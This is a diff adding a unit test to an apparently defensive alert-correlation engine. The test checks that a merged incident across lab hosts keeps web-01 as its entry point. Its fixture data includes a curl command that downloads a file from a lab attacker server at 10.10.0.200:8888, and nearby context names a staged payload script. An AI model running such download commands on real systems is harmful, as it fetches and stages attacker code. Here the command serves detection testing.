@@ -114,6 +114,21 @@ def test_same_sha256_on_two_hosts_creates_artifact_edge():
     assert trace_has(inc, "shared-artifact: alert a2 on ws-01 has the same file hash (sha256) as alert a1 on web-01")
 
 
+def test_entry_host_is_the_first_host_with_a_serious_alert():
+    # Real lab data (S2 seed 12, decision D20): a routine "crontab -l" on the benign workstation
+    # opens an incident 15 s before the attack's first alert on web-01; minutes later alice's
+    # routine SSH login from ws-01 to db-01 links it to the attack incident, so the merged
+    # incident's earliest event is on ws-01. The entry point must still be web-01.
+    c = Correlator(HOSTS)
+    c.add(alert("w1", 0, "ws-01", level=3, command="crontab -l"))
+    c.add(alert("a1", 15, "web-01", level=8, command="curl -s -X POST http://10.10.0.200:8888/file/download -o x"))
+    c.add(alert("a2", 30, "db-01", level=5, src_ip="10.10.0.11"))  # the attacker: web-01 -> db-01
+    c.add(alert("w2", 160, "db-01", level=3, src_ip="10.10.0.13", user="alice"))  # alice: ws-01 -> db-01
+    [inc] = [i for i in c.incidents.values() if i.status == "open"]
+    assert trace_has(inc, "merge:")
+    assert inc.hosts[0] == "ws-01" and inc.entry_host == "web-01"
+
+
 def test_temp_file_name_and_long_command_link_hosts():
     c = Correlator(HOSTS)
     c.add(alert("a1", 0, "web-01", file_path="/tmp/stage/payload.sh"))
